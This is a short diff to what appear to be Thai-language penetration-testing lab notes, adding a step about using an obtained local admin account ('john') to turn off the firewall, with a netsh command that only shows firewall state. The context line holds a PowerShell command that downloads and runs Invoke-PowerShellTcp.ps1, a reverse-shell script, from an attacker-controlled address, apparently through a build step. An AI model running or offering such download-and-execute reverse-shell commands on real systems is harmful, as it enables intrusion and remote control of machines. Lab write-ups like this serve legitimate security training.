@@ -51,3 +51,9 @@ powershell.exe iex (iwr http://172.16.100.68/Invoke-PowerShellTcp.ps1 -UseBasicP
 
 สั่ง Build แล้วเข้าไปดู output
 ![[Pasted image 20260823174446.png]]
+
+ปิด Firewall ด้วย Local Admin ที่ได้มา (่john)
+```
+netsh advfirewall show allprofiles state
+```
+![[Pasted image 20260823180020.png]]
